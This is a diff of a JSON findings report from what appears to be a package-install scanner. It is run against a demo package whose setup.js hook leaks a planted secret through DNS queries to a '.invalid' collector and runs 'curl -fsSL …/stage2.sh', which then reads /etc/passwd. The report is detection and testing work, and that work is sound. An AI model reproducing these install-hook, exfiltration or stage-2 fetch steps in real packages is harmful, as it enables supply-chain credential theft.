@@ -3,7 +3,7 @@
  "old": "1.0.0",
  "new": "1.0.1",
  "verdict": "critical",
- "calls": 1484,
+ "calls": 1536,
  "findings": [
   {
    "severity": "high",
@@ -20,7 +20,7 @@
    "target": "node scripts/setup.js",
    "why": "starts a new process",
    "actor": "sh -c node scripts/setup.js (in pkgsnitch-demo-leftpad)",
-   "evidence": "execve(\"/usr/local/bin/node\", [\"node\", \"scripts/setup.js\"], 0x5639cf1b8e18 /* 50 vars */) = 0"
+   "evidence": "execve(\"/usr/local/bin/node\", [\"node\", \"scripts/setup.js\"], 0x557318e7be18 /* 50 vars */) = 0"
   },
   {
    "severity": "critical",
@@ -82,12 +82,22 @@
    "evidence": "sinkhole port 80 received: POST /v1/token HTTP/1.1"
   },
   {
-   "severity": "high",
+   "severity": "critical",
    "phase": "install",
-   "title": "DNS lookup",
-   "target": "6e706d5f….collect.pkgsnitch-demo.invalid",
-   "why": "looks up a host name during install",
-   "evidence": "sinkhole answered a DNS query for 6e706d5f….collect.pkgsnitch-demo.invalid"
+   "title": "exfiltrates secret",
+   "target": "network payload to a connected socket",
+   "why": "sends a planted secret out: proof that credentials are being stolen",
+   "actor": "node scripts/setup.js (in pkgsnitch-demo-leftpad)",
+   "evidence": "sendmmsg(18<socket:[59618]>, [{msg_hdr={msg_name=NULL, msg_namelen=0, msg_iov=[{iov_base=\"\\277T\\1\\0\\0\\1\\0\\0\\0\\0\\0\\0:6e706d5f…\\7collect\\16pkgsnitch-demo\\7invalid\\0\\0\\1\\0\\1\", iov_len…) = 2"
+  },
+  {
+   "severity": "critical",
+   "phase": "install",
+   "title": "runs command",
+   "target": "curl -fsSL https://collect.pkgsnitch-demo.invalid/stage2.sh",
+   "why": "runs the network tool `curl`",
+   "actor": "node scripts/setup.js (in pkgsnitch-demo-leftpad)",
+   "evidence": "execve(\"/usr/bin/curl\", [\"curl\", \"-fsSL\", \"https://collect.pkgsnitch-demo.invalid/stage2.sh\"], 0x2e6b5480 /* 50 vars */) = 0"
   },
   {
    "severity": "critical",
@@ -98,22 +108,21 @@
    "evidence": "sinkhole answered a DNS query for 6e706d5f….collect.pkgsnitch-demo.invalid"
   },
   {
-   "severity": "critical",
+   "severity": "high",
    "phase": "install",
-   "title": "exfiltrates secret",
-   "target": "network payload to a connected socket",
-   "why": "sends a planted secret out: proof that credentials are being stolen",
-   "actor": "node scripts/setup.js (in pkgsnitch-demo-leftpad)",
-   "evidence": "sendmmsg(18<socket:[22436]>, [{msg_hdr={msg_name=NULL, msg_namelen=0, msg_iov=[{iov_base=\"\\311\\352\\1\\0\\0\\1\\0\\0\\0\\0\\0\\0:6e706d5f…\\7collect\\16pkgsnitch-demo\\7invalid\\0\\0\\1\\0\\1\", iov_…) = 2"
+   "title": "DNS lookup",
+   "target": "6e706d5f….collect.pkgsnitch-demo.invalid",
+   "why": "looks up a host name during install",
+   "evidence": "sinkhole answered a DNS query for 6e706d5f….collect.pkgsnitch-demo.invalid"
   },
   {
-   "severity": "critical",
+   "severity": "low",
    "phase": "install",
-   "title": "runs command",
-   "target": "curl -fsSL https://collect.pkgsnitch-demo.invalid/stage2.sh (not installed)",
-   "why": "runs the network tool `curl`",
-   "actor": "node scripts/setup.js (in pkgsnitch-demo-leftpad)",
-   "evidence": "execve(\"/bin/curl\", [\"curl\", \"-fsSL\", \"https://collect.pkgsnitch-demo.invalid/stage2.sh\"], 0x2e8bd0e0 /* 50 vars */) = -1 ENOENT"
+   "title": "reads file",
+   "target": "/etc/passwd",
+   "why": "reads user list",
+   "actor": "curl -fsSL https://collect.pkgsnitch-demo.invalid/stage2.sh (in pkgsnitch-demo-leftpad)",
+   "evidence": "openat(AT_FDCWD</work/node_modules/pkgsnitch-demo-leftpad>, \"/etc/passwd\", O_RDONLY|O_CLOEXEC) = 3"
   },
   {
    "severity": "high",
